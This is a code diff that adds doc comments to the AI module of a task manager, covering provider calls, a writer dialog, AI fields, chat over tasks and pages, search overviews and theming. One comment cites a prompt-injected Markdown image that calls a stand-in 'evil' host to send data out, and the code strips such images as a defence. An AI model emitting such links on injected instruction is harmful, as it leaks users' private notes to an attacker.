@@ -37,6 +37,7 @@ const AFA = (() => {
   const subtle = () => (W.crypto && W.crypto.subtle) || null;
   const b64 = buf => btoa(String.fromCharCode(...new Uint8Array(buf)));
   const unb64 = s => Uint8Array.from(atob(s), c => c.charCodeAt(0));
+  /** Open (or create) the IndexedDB store "trellis-afa" that keeps this device's key-sealing key. → Promise<IDBDatabase> */
   function idb() {
     return new Promise((res, rej) => {
       if (!W.indexedDB) return rej(new Error("no idb"));
@@ -45,6 +46,7 @@ const AFA = (() => {
       r.onsuccess = () => res(r.result); r.onerror = () => rej(r.error);
     });
   }
+  /** This device's AES-GCM key for sealing the provider key, made once (not extractable) and kept in IndexedDB. → Promise<CryptoKey> */
   async function deviceKey() {
     if (!subtle()) throw new Error("no crypto");
     const db = await idb();
@@ -87,6 +89,7 @@ const AFA = (() => {
   }
   /** The "extra request parameters" JSON object (Settings → AI), or {} when empty or not an object. */
   const extraParams = c => { try { const o = SJ.or(c.extra || "{}", null, { maxBytes: 1048576, maxDepth: 32 }); return o && typeof o === "object" && !Array.isArray(o) ? o : {}; } catch (e) { return {}; } };
+  /** POST JSON with the configured timeout; a non-OK answer throws an "http" error with the provider's message. → Promise of the JSON body */
   async function postJSON(url, headers, body) {
     const r = await timedFetch(url, { method: "POST", headers: Object.assign({ "content-type": "application/json" }, headers), body: JSON.stringify(body) });
     let j = {}; try { j = await r.json(); } catch (e) {}
@@ -95,6 +98,7 @@ const AFA = (() => {
     return j;
   }
   const toMsgs = input => (Array.isArray(input) ? input : [{ role: "user", content: String(input) }]);
+  /** Ask the user-configured provider (Anthropic, OpenAI-compatible or Gemini) with the sealed key: system prompt, effort, extra parameters, images. → Promise<string> */
   async function webText(input, o = {}) {
     const c = cfg(); const key = await KS.get(); const model = modelOf(c);
     if (!model) throw err("config", IT("errModel"));
@@ -115,6 +119,7 @@ const AFA = (() => {
     if (j.stop_reason === "refusal") throw err("refusal", IT("errRefuse"));
     return (j.content || []).filter(b => b.type === "text").map(b => b.text).join("");
   }
+  /** The JSON in a model answer: the whole text (a code fence stripped), else its first {…} or […] block, parsed safely (SafeJSON limits). → value or null */
   function extractJSON(s) {
     s = String(s || "").trim().replace(/^```(?:json)?\s*|\s*```$/g, "");
     { const r = SJ.parse(s, { maxBytes: 4194304, maxDepth: 64 }); if (r.ok) return r.value; }
@@ -127,6 +132,7 @@ const AFA = (() => {
     text: (p, o) => webText(p, o),
   });
   const webOn = () => webAllowed() && cfg().enabled;
+  /** Install the own-key adapter as CAP.sample while it is configured and enabled (and remove it when not), so the rest of the app can use it. */
   function applyWeb() {
     if (typeof CAP === "undefined") return;
     if (webOn()) { if (!CAP.sample) CAP.sample = webAdapter; }
@@ -149,6 +155,7 @@ const AFA = (() => {
   /** Text from the active model. input: a prompt string or [{role, content}] ending on a user turn. */
   /* no call in the sandbox or while locked; secrets redacted (js/security/redaction.js) */
   const gate = x => { if (Sandbox.active || isLocked()) throw err("off", LX("aib.off")); const r = W.W11X && W.W11X.redact; return !r ? x : typeof x === "string" ? r(x) : Array.isArray(x) ? x.map(m => (m && typeof m.content === "string" ? Object.assign({}, m, { content: r(m.content) }) : m)) : x; };
+  /** Ask the AI for text, through the first available provider (claude.ai host, the apps' adapter, the user's endpoint); throws "unavailable" with the reason. → Promise<string> */
   async function ask(input, o = {}) {
     input = gate(input); T.prompts.push(input);
     const st = status(); if (!st.ok) throw err("unavailable", st.why);
@@ -165,6 +172,7 @@ const AFA = (() => {
     if (st.kind === "app") return String(await appAdapter().text(flat(), { system: sys }));
     return webText(input, { system: sys });
   }
+  /** Ask the AI for JSON (the host's JSON mode, else ask + extractJSON). Layered by js/ai/voice-capture.js (Layers afa:askJSON). → Promise of the value */
   async function askJSON(prompt, o = {}) {
     prompt = gate(prompt); T.prompts.push(prompt);
     const st = status(); if (!st.ok) throw err("unavailable", st.why);
@@ -173,6 +181,7 @@ const AFA = (() => {
     return webAdapter.json(prompt);
   }
   const errText = e => (e && e.code === "not_granted" ? IT("errGrant") : e && e.code === "rate_limited" ? IT("errRate") : (e && e.message) || IT("errAny"));
+  /** The "AI isn't available" notice with its reason and, outside claude.ai and the apps, a button to AI settings. */
   const unavailableHTML = (st = status()) => `<div class="afa-off" role="status"><strong>${esc(IT("unavailable"))}</strong><span>${esc(st.why || "")}</span>${!isHost() && !isApp() ? `<button type="button" class="btn sm" data-act="afa-settings">${esc(IT("openSettings"))}</button>` : ""}</div>`;
   ACT["afa-settings"] = () => { if (typeof closeModal === "function") closeModal(); if (S.openId && typeof closeDrawer === "function") closeDrawer(); go("settings/ai"); };
 
@@ -186,6 +195,7 @@ const AFA = (() => {
     if (d.url) { const r = await fetch(d.url); return r.blob(); }
     throw err("empty", IT("errAny"));
   }
+  /** Transcribe a recording with the provider's speech-to-text model (multipart upload, timeout). → Promise<string> */
   async function transcribe(blob, name) {
     const st = status(); if (!st.stt) throw err("unavailable", IT("noStt"));
     const c = cfg(); const key = await KS.get(); const fd = new FormData();
@@ -213,6 +223,7 @@ const AFA = (() => {
   /* Target languages: the English name goes into the prompt; the option shows the name in the UI language (Intl.DisplayNames). */
   const LANG_CODES = { English: "en", Spanish: "es", French: "fr", German: "de", Italian: "it", Portuguese: "pt", Dutch: "nl", Polish: "pl", Russian: "ru", Ukrainian: "uk", Turkish: "tr", Arabic: "ar", Persian: "fa", Hebrew: "he", Hindi: "hi", Japanese: "ja", Korean: "ko", "Chinese (Simplified)": "zh-Hans", "Chinese (Traditional)": "zh-Hant", Swedish: "sv", Danish: "da", Finnish: "fi", Czech: "cs", Hungarian: "hu", Romanian: "ro", Greek: "el", Bulgarian: "bg", Thai: "th", Vietnamese: "vi", Indonesian: "id" };
   const LANGS = Object.keys(LANG_CODES);
+  /** A translation target's name in the interface language (Intl.DisplayNames), else as written. */
   const langLabel = l => { try { const ui = document.documentElement.lang || "en"; if (/^en/.test(ui)) return l; return new Intl.DisplayNames([ui], { type: "language" }).of(LANG_CODES[l]) || l; } catch (e) { return l; } };
   const TONES = [["professional", "Professional"], ["friendly", "Friendly"], ["casual", "Casual"], ["confident", "Confident"], ["direct", "Direct"]];
   const ACTIONS = [
@@ -222,6 +233,7 @@ const AFA = (() => {
   const WS = { target: null, action: null, result: "", items: null, busy: false, error: "", lang: lsGet("afa-lang", "English"), tone: "professional", ask: "", img: null };
   T.WS = WS;
   const ctx = tgt => (tgt && tgt.title ? `Document title: ${tgt.title}\n` : "");
+  /** The writer prompt for an action (improve, shorter, longer, fix, tone, translate, summarise, ask, continue, items, image) on the target text or its selection. */
   function promptFor(action, tgt, extra) {
     const t = tgt.sel ? tgt.sel.text : tgt.text; const whole = tgt.text || "";
     const body = `\n\nText:\n"""\n${t}\n"""`;
@@ -247,7 +259,9 @@ const AFA = (() => {
     if (action) run(action);
     else if (action === undefined && tgt && tgt.focusAsk) setTimeout(() => { const i = $1("#afaAsk"); if (i) i.focus(); }, 20);
   }
+  /** The label of a writer action. */
   const actLabel = a => { const x = ACTIONS.find(y => y[0] === a); return x ? IT("act." + a, x[1]) : a === "tone" ? IT("act.tone") : a === "translate" ? IT("act.translate") : a === "ask" ? IT("act.ask") : a === "image" ? IT("act.image") : a; };
+  /** The AI writer dialog: scope, actions, tone and language pickers, the ask box, then the result with Replace / Insert / Copy / Retry. */
   function writerHTML() {
     const st = status(); const tgt = WS.target || { text: "" };
     const scope = tgt.sel ? IT("scopeSel", 0, { count: tgt.sel.text.length }) : (tgt.text || "").trim() ? IT("scopeAll") : IT("scopeEmpty");
@@ -274,6 +288,7 @@ const AFA = (() => {
     }
     return h + (WS.result || WS.items || WS.img ? "" : `<div class="row-btns"><button type="button" class="btn" data-act="close-modal">${esc(IT("close"))}</button></div>`);
   }
+  /** Redraw the writer dialog in place (keeping the typed question), or open it. */
   function renderWriter() {
     const mw = $1("#modalWrap"); const m = mw && !mw.hidden && $1(".modal.afa-writer", mw);
     if (m) { const q = $1("#afaAsk"); if (q) WS.ask = q.value; m.innerHTML = writerHTML(); return; }
@@ -281,6 +296,7 @@ const AFA = (() => {
   }
   ACT["afa-tone"] = el => { WS.tone = el.value; };
   ACT["afa-lang"] = el => { WS.lang = el.value; lsSet("afa-lang", el.value); };
+  /** Run a writer action on the current target: asks the model (an image for "image"), keeps the result for the dialog and re-renders. */
   async function run(action, extra) {
     if (!WS.target || WS.busy) return;
     const tgt = WS.target; WS.action = action; WS.result = ""; WS.items = null; WS.img = null; WS.error = ""; WS.busy = true; WS.last = [action, extra]; renderWriter();
@@ -306,6 +322,7 @@ const AFA = (() => {
   ACT["afa-discard"] = () => { WS.result = ""; WS.items = null; WS.img = null; WS.action = null; WS.error = ""; closeModal(); };
   ACT["afa-copy"] = () => { const v = ($1("#afaResult") || {}).value || WS.result; Promise.resolve(navigator.clipboard && navigator.clipboard.writeText(v)).then(() => toast(IT("copied")), () => {}); };
   const outText = () => { const ta = $1("#afaResult"); return (ta ? ta.value : WS.result).replace(/\s+$/, ""); };
+  /** Insert out into cur after the target's selection (or at the end), with a blank line or space as separator. → the new text */
   function insertText(cur, tgt, out, cont) {
     const at = tgt.sel ? tgt.sel.end : cur.length; const before = cur.slice(0, at), after = cur.slice(at);
     const sep = !before.trim() ? "" : cont && !/\n$/.test(before) ? (/\s$/.test(before) ? "" : " ") : /\n\n$/.test(before) ? "" : /\n$/.test(before) ? "\n" : "\n\n";
@@ -361,6 +378,7 @@ const AFA = (() => {
 
   /* -- the drawer notes: target, selection, entry points -- */
   let snap = null; // selection captured before the AI button takes focus
+  /** The selection in the open task's notes (plain text area or rich editor). → {start, end, text} or null */
   function notesSelection() {
     const t = S.tasks[S.openId]; if (!t) return null; const notes = t.notes || "";
     const ta = $1("#drawer #d-notes");
@@ -374,6 +392,7 @@ const AFA = (() => {
     }
     return null;
   }
+  /** The writer target for the open task's notes: its text, the selection to act on and how to write the result back. → target or null */
   function drawerTarget(sel) {
     const t = S.tasks[S.openId]; if (!t) return null; const id = t.id;
     if (sel && sel.caret) sel = { start: sel.start, end: sel.start, text: "", caretOnly: true };
@@ -387,6 +406,7 @@ const AFA = (() => {
   /* Document pages (js/notes/pages.js): a page body, or a task opened as a full page. */
   const pageCtx = () => { const m = /^(page|taskpage)-(.+)$/.exec(String(S.route || "")); if (!m || S.search) return null; return m[1] === "page" ? (W.AFP && W.AFP.get && W.AFP.get(m[2]) ? { kind: "page", id: m[2] } : null) : (S.tasks[m[2]] ? { kind: "task", id: m[2] } : null); };
   const pageBody = c => c.kind === "page" ? (W.AFP.get(c.id) || {}).body || "" : (S.tasks[c.id] || {}).notes || "";
+  /** The selection inside a page (or a task's rich notes on a page), mapped to the page body. → {start, end, text} or null */
   function pageSelection(c) {
     const body = pageBody(c); const s = W.getSelection && W.getSelection(); const txt = s && !s.isCollapsed ? String(s.toString()) : "";
     const ta = document.activeElement && document.activeElement.tagName === "TEXTAREA" && document.activeElement.closest(".afp-body") ? document.activeElement : null;
@@ -395,6 +415,7 @@ const AFA = (() => {
     const i = body.indexOf(t2); const tr = t2.trim(); const j = i >= 0 ? i : body.indexOf(tr);
     return j >= 0 ? { start: j, end: j + (i >= 0 ? t2 : tr).length, text: i >= 0 ? t2 : tr } : { start: body.length, end: body.length, text: t2, unplaced: true };
   }
+  /** The writer target for a page or a page's task (not locked or deleted). → target or null */
   function pageTarget(c, sel) {
     const p = c.kind === "page" ? W.AFP.get(c.id) : S.tasks[c.id]; if (!p || p.locked || p.deletedAt) return null;
     const useSel = sel && sel.text && !sel.unplaced ? sel : null;
@@ -403,6 +424,7 @@ const AFA = (() => {
       apply: v => { if (c.kind === "page") W.AFP.update(c.id, { body: v }); else { const x = S.tasks[c.id]; if (!x) return; x.notes = v; saveTask(x); } if (W.AFP && W.AFP.editors && W.AFP.editors.clear) { /* editors re-mount on render */ } if (typeof renderBody === "function") renderBody(); },
     };
   }
+  /** Open the writer for the open page or task notes (o.page: prefer the page), optionally running an action at once. */
   function openForDrawer(action, o = {}) {
     const pc = o.page ? pageCtx() : null;
     if (pc) { const sel = snap || pageSelection(pc); snap = null; const tgt = pageTarget(pc, sel); if (!tgt) return; if (o.focusAsk) tgt.focusAsk = true; openWriter(tgt, action); return; }
@@ -424,12 +446,14 @@ const AFA = (() => {
     const tools = $1("#viewBody .afp-tools"); if (!tools || tools.querySelector(".afa-btn") || $1("#viewBody .afp-locked")) return;
     tools.insertAdjacentHTML("beforeend", `<button type="button" class="btn sm afa-btn" data-act="afa-page-open" title="${esc(IT("aiTip"))}">${ic("spark")}<span>${esc(IT("aiBtn"))}</span></button>`);
   });
+  /** The heading row above the drawer's notes, where the AI button goes. → element or null */
   function notesHead() {
     const dr = $1("#drawer"); if (!dr) return null;
     const host = $1("#d-notes", dr) || $1("#d-notes-preview", dr) || $1("#ux-rich", dr) || $1(".afe-root,[data-afe]", dr);
     if (host) { let n = host.parentElement; while (n && n !== dr) { const h = n.querySelector(":scope > .section-t"); if (h) return h; n = n.parentElement; } }
     return $all(".section-t", dr).find(h => /^\s*Notes\b/.test(h.textContent) || h.querySelector('[data-act="d-notes-mode"],[data-act="ux-notes-mode"]')) || null;
   }
+  /** Add the AI writer button to the drawer's notes heading (once). */
   function decorateDrawer() {
     const h = notesHead(); if (!h || h.querySelector(".afa-btn")) return;
     const wrap = h.querySelector(".hstack") || h;
@@ -438,6 +462,7 @@ const AFA = (() => {
   DRAWER_AFTER.push(() => decorateDrawer());
   /* Ctrl/Cmd+J in the notes; "/ai " at the start of a line opens Ask AI. */
   const inPage = el => !!(el && el.closest && el.closest("#viewBody .afp-body"));
+  /** Whether el is inside a page body or the open task's notes (where the writer's keyboard shortcut applies). */
   const inNotes = el => inPage(el) || !!(el && el.closest && el.closest("#drawer") && (el.id === "d-notes" || el.closest("#ux-rich,.afe-root,[data-afe],[contenteditable=true]")));
   document.addEventListener("keydown", e => {
     if ((e.ctrlKey || e.metaKey) && !e.shiftKey && !e.altKey && (e.key || "").toLowerCase() === "j" && inNotes(e.target)) {
@@ -469,11 +494,13 @@ const AFA = (() => {
   const AF = { busy: {} };
   /* Values live where the database module keeps property values: task.cf[propId] (a string). */
   const getV = (task, prop) => { const v = ((task && task.cf) || {})[prop && prop.id]; return v == null ? "" : typeof v === "object" ? String(v.text || "") : String(v); };
+  /** Store an AI field's value on a task (task.cf[prop.id]) and save it. */
   function setV(taskId, prop, text) {
     const t = S.tasks[taskId]; if (!t || !prop) return;
     t.cf = Object.assign({}, t.cf || {}, { [prop.id]: text }); saveTask(t);
   }
   const srcText = t => [t.title, t.notes || "", (t.steps || []).map(s => "- " + s.text).join("\n")].filter(Boolean).join("\n\n");
+  /** Fill an AI field (summary, keywords, translation, custom prompt) of a task from its title and notes; one request per task and field at a time. */
   async function fillField(taskId, prop, kind) {
     const t = S.tasks[taskId]; if (!t || AF.busy[taskId + prop.id]) return; AF.busy[taskId + prop.id] = true;
     try {
@@ -484,6 +511,7 @@ const AFA = (() => {
     delete AF.busy[taskId + prop.id];
     if (typeof scheduleRender === "function") scheduleRender(); if (S.openId === taskId && typeof renderDrawer === "function") renderDrawer();
   }
+  /** A database property type for an AI field kind: renders the value, or a Fill button while empty. */
   const fieldType = (kind, label) => ({
     label, ai: true,
     render: (task, prop) => { const v = getV(task, prop); return v ? `<span class="afa-field" title="${esc(v)}">${esc(v)}</span>` : `<span class="afa-field muted">${esc(AF.busy[task.id + (prop && prop.id)] ? IT("thinking") : "—")}</span>`; },
@@ -504,6 +532,7 @@ const AFA = (() => {
     const f = p.fields.find(x => x.id === id); if (el.value && LANGS.includes(el.value)) f.lang = el.value; else delete f.lang;
     saveProject(p); if (typeof toast === "function") toast(LX("w9a.trLangSet", "{name} translates into {lang}", { name: f.name, lang: langLabel(f.lang || WS.lang || "English") }));
   };
+  /** Register the AI field types with the database (AFDB.registerType, else PROP_TYPES). → false while the database isn't loaded */
   function registerProps() {
     if (typeof PROP_TYPES !== "object" || !PROP_TYPES) return false;
     const reg = (id, def) => { try { if (W.AFDB && typeof W.AFDB.registerType === "function") W.AFDB.registerType(id, def); else PROP_TYPES[id] = def; } catch (e) { PROP_TYPES[id] = def; } };
@@ -519,6 +548,7 @@ const AFA = (() => {
   const chatSrc = () => (typeof lpGet === "function" ? lpGet("afaChatSrc", null) : null); // null = everything
   const words = s => String(s || "").toLowerCase().split(/[^\p{L}\p{N}]+/u).filter(w => w.length > 2);
   const liveAll = () => Object.values(S.tasks).filter(t => !t.deletedAt);
+  /** Whether task t is in the chat's chosen sources (projects, "__loose" tasks; none chosen = everything). */
   function inScope(t, src) {
     if (!src || !src.length) return true;
     if (t.projectId && src.includes(t.projectId)) return true;
@@ -538,25 +568,31 @@ const AFA = (() => {
     const hits = scored.filter(x => x.s > 0).slice(0, n); const fill = hits.length < 8 ? scored.filter(x => x.s === 0 && !x.t.completedAt).slice(0, 8 - hits.length) : [];
     return hits.concat(fill).map(x => x.t);
   }
+  /** One task as a context line for the model: [t:id] title, status, project, due date, tags. */
   const line = t => `[t:${t.id}] ${t.title} — ${t.status}${t.projectId && S.projects[t.projectId] ? ", project " + S.projects[t.projectId].name : ""}${t.due ? ", due " + t.due : ""}${(t.tags || []).length ? ", #" + t.tags.join(" #") : ""}${t.completedAt ? ", done" : ""}${t.notes ? "\n  notes: " + t.notes.replace(/\s+/g, " ").slice(0, 400) : ""}`;
   /* Document pages (js/notes/pages.js) as sources: source id "__pages", cited as [p:<id>]. */
   const pagesOn = src => !!(W.AFP && typeof W.AFP.pages === "function") && (!src || !src.length || src.includes("__pages"));
+  /** The pages most related to question q (shared words), up to n, when pages are among the sources. */
   function retrievePages(q, src, n = 8) {
     if (!pagesOn(src)) return [];
     const qw = new Set(words(q));
     return W.AFP.pages().map(p => { const tw = words((p.title || "") + " " + (p.body || "")); let s = 0; tw.forEach(w => { if (qw.has(w)) s++; }); if (words(p.title).some(w => qw.has(w))) s += 3; return { p, s }; })
       .filter(x => x.s > 0).sort((a, b) => b.s - a.s).slice(0, n).map(x => x.p);
   }
+  /** One page as a context line for the model: [p:id] title and the start of its text. */
   const pageLine = p => `[p:${p.id}] Page "${p.title || "Untitled"}"${p.body ? "\n  text: " + String(p.body).replace(/\[\[[^\]]*\]\]/g, "").replace(/\s+/g, " ").slice(0, 500) : ""}`;
+  /** The chat's context for question q: related tasks and projects (contextBlock0) plus related pages. → {list, pages, text} */
   function contextBlock(q, src) {
     const pgs = retrievePages(q, src); const pageText = pgs.length ? `\nRelevant pages:\n${pgs.map(pageLine).join("\n")}` : "";
     const r = contextBlock0(q, src); r.text += pageText; r.pages = pgs; return r;
   }
+  /** The task part of the chat context: today's date, the projects and the tasks most related to q. → {list, text} */
   function contextBlock0(q, src) {
     const list = retrieve(q, src); const projs = Object.values(S.projects).filter(p => !p.deletedAt && (!src || !src.length || src.includes(p.id)));
     return { list, text: `Today is ${typeof today === "function" ? today() : ""}.\nProjects: ${projs.map(p => `${p.name} (${p.status})`).join("; ") || "none"}.\nRelevant items from the user's Trellis (tasks and notes):\n${list.map(line).join("\n") || "(none)"}` };
   }
   const CHAT_SYS = "You answer questions about the user's own tasks and notes in Trellis (a GTD task manager), using only the items given. Cite items and pages you rely on with their id in square brackets exactly as given, like [t:abc123] or [p:xyz]. If the items don't answer the question, say so briefly. Be concise; Markdown is fine.";
+  /** An answer as HTML (sanitised Markdown) with [t:id] / [p:id] citations as links to the task or page. */
   function citeHTML(md) {
     const ids = []; const src = String(md || "").replace(/\[([tp]):([\w-]+)\]/g, (m, k, id) => { ids.push([k, id]); return "AFACITE" + (ids.length - 1) + "X"; });
     let h = typeof notesMarkdownHTML === "function" ? notesMarkdownHTML(src) : esc(src).replace(/\n/g, "<br>");
@@ -567,6 +603,7 @@ const AFA = (() => {
     // rtc (SUP-02): a model answer never loads a remote image by itself (prompt-injected ![](https://evil/?d=…) exfiltration)
     return W.TrellisSafe ? W.TrellisSafe.aiHTML(h) : h.replace(/<img\b[^>]*>/gi, "");
   }
+  /** Send a chat question with the workspace context and add the answer (or the error) to the conversation. */
   async function chatSend(q) {
     if (CH.busy || !q.trim()) return;
     CH.msgs.push({ role: "user", content: q.trim() }); CH.busy = true; CH.error = ""; renderChat();
@@ -577,6 +614,7 @@ const AFA = (() => {
     } catch (e) { CH.error = errText(e); }
     CH.busy = false; renderChat();
   }
+  /** Redraw the AI chat page (only while it is open) and scroll to the newest message. */
   function renderChat() { if (S.route === "ai-chat" && !S.search && typeof renderBody === "function") { renderBody(); const l = $1(".afa-chat-log"); if (l) l.scrollTop = l.scrollHeight; } }
   ROUTES.push(r => r === "ai-chat" ? { kind: "afa-chat", title: IT("chatTitle"), sub: IT("chatSub"), noQuickAdd: true } : null);
   BODY["afa-chat"] = () => {
@@ -599,10 +637,12 @@ const AFA = (() => {
      4. AI OVERVIEW IN SEARCH
      === */
   const OV = { q: "", text: "", busy: false, error: "" };
+  /** The tasks a search matches (the search dialect), else the best context matches, for the AI overview. */
   function searchResults(q) {
     try { const f = typeof compileSearchQuery === "function" ? compileSearchQuery(q) : compileFilter(q); const l = liveAll().filter(f.test); if (l.length) return l; } catch (e) {}
     return retrieve(q, null, 15);
   }
+  /** Ask the model for an overview of what the current search found, shown above the results. */
   async function overview() {
     const q = S.search; if (!q || OV.busy) return;
     OV.q = q; OV.busy = true; OV.text = ""; OV.error = ""; renderBody();
@@ -687,6 +727,7 @@ const AFA = (() => {
      6. SETTINGS → AI: status and the web provider
      === */
   const AIS = { msg: "" };
+  /** The AI Settings section: status, provider, address, model, key (sealed on this device), timeout, effort, extra parameters, images. */
   function aiSettingsHTML() {
     const st = status(); const c = cfg();
     let h = `<p class="afa-st ${st.ok ? "ok" : ""}" role="status"><strong>${esc(IT("stLabel"))}:</strong> ${esc(st.ok ? st.label : IT("unavailable"))}${st.ok ? "" : ` · ${esc(st.why)}`}</p>`;
@@ -726,7 +767,9 @@ const AFA = (() => {
   const lp = (k, d) => (typeof lpGet === "function" ? lpGet(k, d) : d);
   /** An installed font's family name, safe inside a quoted CSS string: letters, digits, space, - and _, at most 100. */
   const fontClean = s => String(s || "").replace(/[^\p{L}\p{N} _-]/gu, "").replace(/\s+/g, " ").trim().slice(0, 100);
+  /** Whether font n is installed (its width differs from the generic fallbacks on a canvas). */
   const fontHere = n => { try { const c = document.createElement("canvas").getContext("2d"); const w = f => ((c.font = "40px " + f), c.measureText("mmmwwwlli10").width); return ["monospace", "serif"].some(g => w(`"${n}", ${g}`) !== w(g)); } catch (e) { return false; } };
+  /** Apply the font, text size and custom theme colours (one style element, #afaLook). */
   function applyLook() {
     let el = document.getElementById("afaLook"); if (!el) { el = document.createElement("style"); el.id = "afaLook"; document.head.appendChild(el); }
     const th = lp("afaTheme", null); let ff = FONTS[lp("afaFont", "theme")] || null; const sc = +lp("afaScale", 100) || 100;
@@ -744,7 +787,9 @@ const AFA = (() => {
     el.textContent = css;
     document.documentElement.dataset.afaFont = lp("afaFont", "theme");
   }
+  /** The theme colour tokens as the page now computes them. → {token: colour} */
   function currentColors() { const cs = getComputedStyle(document.documentElement); const o = {}; TOKENS.forEach(k => { const v = cs.getPropertyValue("--" + k).trim(); if (v && COLOR_RE.test(v)) o[k] = v; }); return o; }
+  /** The current look as a theme file (name, mode, colours, font, size). → JSON text */
   function themeJSON() {
     const mode = lp("theme", "system"); const dark = document.documentElement.dataset.theme === "dark" || (mode === "system" && W.matchMedia && W.matchMedia("(prefers-color-scheme: dark)").matches);
     const th = lp("afaTheme", null);
@@ -766,6 +811,7 @@ const AFA = (() => {
   /** Save a text file the user asked for (saveDownload: CAP.downloads, else a link) and toast whether it was saved. */
   function saveFile(name, text, type) { saveDownload(name, text, type).then(ok => toast(ok ? IT("savedF", 0, { name }) : IT("notSaved"))); }
   T.saveFile = saveFile;
+  /** Settings → Appearance → Font: font, custom font name with suggestions, and text size. */
   function lookHTML() {
     const ff = lp("afaFont", "theme"), sc = +lp("afaScale", 100) || 100, th = lp("afaTheme", null);
     const FL = { theme: IT("fTheme"), system: IT("fSystem"), serif: IT("fSerif"), rounded: IT("fRounded"), mono: IT("fMono"), readable: IT("fReadable") };
@@ -778,6 +824,7 @@ const AFA = (() => {
   SETTINGS_SECTIONS.push({ id: "afa-look", title: () => IT("lookTitle"), html: lookHTML }); cat("afa-look", "appearance");
   /* Customise theme: a colour picker per theme token for light and dark (the theme file's colours), live, with a reset. */
   const hex = v => { v = String(v || "").trim(); if (/^#[0-9a-f]{6}$/i.test(v)) return v; if (/^#[0-9a-f]{3}$/i.test(v)) return "#" + v.slice(1).split("").map(c => c + c).join(""); const m = /^rgba?\((\d+),\s*(\d+),\s*(\d+)/.exec(v); return m ? "#" + [m[1], m[2], m[3]].map(n => (+n).toString(16).padStart(2, "0")).join("") : "#888888"; };
+  /** Settings → Appearance → Custom theme: colour pickers per token, theme file import and export. */
   function customHTML() {
     const th = lp("afaTheme", null) || {}; const cur = currentColors(); const dark = document.documentElement.dataset.theme === "dark" || (lp("theme", "system") === "system" && W.matchMedia && W.matchMedia("(prefers-color-scheme: dark)").matches);
     const col = m => TOKENS.map(k => { const v = (th.colors && th.colors[m] && th.colors[m][k]) || (m === (dark ? "dark" : "light") ? cur[k] : ""); return `<label class="afa-cc"><input type="color" data-act-change="afa-cc" data-m="${m}" data-k="${esc(k)}" value="${esc(hex(v))}"><code>--${esc(k)}</code></label>`; }).join("");
@@ -801,6 +848,7 @@ const AFA = (() => {
      8. @PERSON MENTIONS
      === */
   const people = () => [...new Set((S.settings.people || []).map(p => p.name).filter(Boolean).concat(TrellisSpaces.mentionNames()))];
+  /** The people @mentioned in text (W5B.mentionsIn, else a Unicode-aware match on the known names). */
   const mentionsIn = text => (typeof W5B !== "undefined" && W5B.mentionsIn ? W5B.mentionsIn(text || "", people()) : people().filter(n => new RegExp("(^|[^\\p{L}\\p{N}])@" + n.replace(/[.*+?^${}()|[\]\\]/g, "\\$&") + "(?![\\p{L}\\p{N}])", "iu").test(text || "")));
   /** [{task, person, where: "notes"|"comment", at}] newest first. */
   function allMentions() {
@@ -823,6 +871,7 @@ const AFA = (() => {
   /* "@" in the notes suggests known people */
   const MP = { el: null, q: "", names: [] };
   const closePick = () => { const p = $1("#afaMenPick"); if (p) p.remove(); MP.names = []; };
+  /** The @name being typed before the caret in a text area, or null. */
   function mentionQuery(ta) { const m = /(^|[\s(])@([\p{L}\p{N}][\p{L}\p{N} .'-]{0,24})?$/u.exec(ta.value.slice(0, ta.selectionStart)); return m ? (m[2] || "") : null; }
   document.addEventListener("input", e => {
     const ta = e.target; if (!ta || ta.id !== "d-notes") return;
@@ -833,6 +882,7 @@ const AFA = (() => {
     if (!p) { p = document.createElement("div"); p.id = "afaMenPick"; p.className = "afa-pick"; p.setAttribute("role", "listbox"); ta.insertAdjacentElement("afterend", p); }
     p.innerHTML = names.map((n, i) => `<button type="button" role="option" class="${i ? "" : "on"}" data-act="afa-mention" data-v="${esc(n)}">@${esc(n)}</button>`).join("");
   });
+  /** Complete the @mention being typed with name and close the picker. */
   function pickMention(name) {
     const ta = MP.el || $1("#d-notes"); if (!ta) return; const c = ta.selectionStart; const start = c - MP.q.length;
     ta.value = ta.value.slice(0, start) + name + " " + ta.value.slice(c); ta.selectionStart = ta.selectionEnd = start + name.length + 1; closePick();
